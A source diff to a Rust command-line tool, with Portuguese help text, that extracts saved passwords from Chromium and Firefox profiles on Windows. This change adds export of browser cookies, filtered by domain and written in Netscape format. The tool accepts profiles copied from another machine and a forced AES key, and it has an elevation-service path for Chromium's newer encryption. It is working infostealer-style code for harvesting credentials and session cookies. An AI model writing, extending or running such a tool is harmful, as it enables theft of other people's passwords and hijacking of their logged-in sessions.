@@ -1,5 +1,6 @@
 mod asn1;
 mod browsers;
+mod cookies;
 mod crypto;
 mod db;
 mod elevator;
@@ -17,40 +18,52 @@ use crate::browsers::Profile;
 #[command(
     name = "rakes",
     version,
-    about = "Extrai credenciais salvas de navegadores no Windows"
+    about = "Extrai credenciais e cookies de navegadores no Windows"
 )]
-struct Cli {
+pub struct Cli {
     /// Diretório "User Data" de um perfil copiado de outra máquina
     #[arg(long)]
-    user_data: Option<PathBuf>,
+    pub user_data: Option<PathBuf>,
 
     /// Chave AES-256 em base64 (pula o DPAPI)
     #[arg(long)]
-    key: Option<String>,
+    pub key: Option<String>,
 
     /// Só Firefox (NSS), ignorando navegadores Chromium
     #[arg(long)]
-    firefox: bool,
+    pub firefox: bool,
+
+    /// Exporta cookies em vez de credenciais
+    #[arg(long)]
+    pub cookies: bool,
+
+    /// Filtra cookies por trecho do domínio
+    #[arg(long)]
+    pub domain: Option<String>,
+
+    /// Grava os cookies em formato Netscape no caminho informado
+    #[arg(long)]
+    pub out: Option<PathBuf>,
 
     /// Senha mestra do Firefox (vazio se não houver)
     #[arg(long)]
-    master_password: Option<String>,
+    pub master_password: Option<String>,
 
     /// Não tentar o serviço de elevação (desliga v20)
     #[arg(long)]
-    no_elevated: bool,
+    pub no_elevated: bool,
 
-    /// Inclui registros com senha ilegível
+    /// Inclui registros ilegíveis
     #[arg(long)]
-    all: bool,
+    pub all: bool,
 
     /// Saída JSON
     #[arg(long)]
-    json: bool,
+    pub json: bool,
 
     /// Saída CSV
     #[arg(long)]
-    csv: bool,
+    pub csv: bool,
 }
 
 struct Found {
@@ -69,6 +82,19 @@ fn epoch(us: Option<i64>) -> String {
         .unwrap_or_else(|| "-".into())
 }
 
+fn forced_key(cli: &Cli) -> Result<Option<[u8; 32]>> {
+    match &cli.key {
+        Some(k) => {
+            let raw = base64::engine::general_purpose::STANDARD.decode(k)?;
+            Ok(Some(
+                raw.try_into()
+                    .map_err(|_| anyhow!("--key precisa de exatamente 32 bytes em base64"))?,
+            ))
+        }
+        None => Ok(None),
+    }
+}
+
 fn collect_firefox(cli: &Cli) -> Result<Vec<Found>> {
     let master = cli.master_password.clone().unwrap_or_default();
     Ok(firefox::dump(&master, cli.all)?
@@ -84,7 +110,7 @@ fn collect_firefox(cli: &Cli) -> Result<Vec<Found>> {
         .collect())
 }
 
-fn collect_chromium(cli: &Cli) -> Result<Vec<Found>> {
+fn collect_chromium(cli: &Cli, forced: Option<[u8; 32]>) -> Result<Vec<Found>> {
     let profiles: Vec<Profile> = match &cli.user_data {
         Some(dir) => {
             if !dir.exists() {
@@ -99,24 +125,13 @@ fn collect_chromium(cli: &Cli) -> Result<Vec<Found>> {
         bail!("nenhum perfil de navegador encontrado");
     }
 
-    let forced_key: Option<[u8; 32]> = match &cli.key {
-        Some(k) => {
-            let raw = base64::engine::general_purpose::STANDARD.decode(k)?;
-            Some(
-                raw.try_into()
-                    .map_err(|_| anyhow!("--key precisa de exatamente 32 bytes em base64"))?,
-            )
-        }
-        None => None,
-    };
-
     let mut found: Vec<Found> = Vec::new();
 
     for p in &profiles {
         eprintln!("[*] {}", p.browser);
 
-        let key = match &forced_key {
-            Some(k) => *k,
+        let key = match forced {
+            Some(k) => k,
             None => match crypto::key_from_local_state(&p.user_data.join("Local State")) {
                 Ok(k) => k,
                 Err(e) => {
@@ -127,7 +142,13 @@ fn collect_chromium(cli: &Cli) -> Result<Vec<Found>> {
         };
 
         let tmp = tempfile::tempdir()?;
-        let copied = db::copy_login_db(&p.dir, tmp.path())?;
+        let copied = match db::copy_login_db(&p.dir, tmp.path()) {
+            Ok(c) => c,
+            Err(e) => {
+                eprintln!("    login data: {e}");
+                continue;
+            }
+        };
 
         for r in db::rows(&copied)? {
             if r.blob.is_empty() {
@@ -167,11 +188,24 @@ fn collect_chromium(cli: &Cli) -> Result<Vec<Found>> {
 
 fn main() -> Result<()> {
     let cli = Cli::parse();
+    let forced = forced_key(&cli)?;
+
+    if cli.cookies {
+        return cookies::run(
+            cli.user_data.as_ref(),
+            forced.as_ref(),
+            cli.no_elevated,
+            cli.all,
+            cli.domain.as_deref(),
+            cli.out.as_ref(),
+            cli.json,
+        );
+    }
 
     let found = if cli.firefox {
         collect_firefox(&cli)?
     } else {
-        collect_chromium(&cli)?
+        collect_chromium(&cli, forced)?
     };
 
     if cli.json {
@@ -232,7 +266,7 @@ fn main() -> Result<()> {
         );
     }
 
-    eprintln!("[+] {} credencial(is)", found.len());
+    eprintln!("[+] {} credential(is)", found.len());
     Ok(())
 }
 
@@ -248,7 +282,6 @@ mod tests {
 
     #[test]
     fn data_valida_formata() {
-        // 2026-01-01 00:00:00 UTC em microssegundos desde 1601
         assert_eq!(epoch(Some(13_411_699_200_000_000)), "2026-01-01");
     }
 }
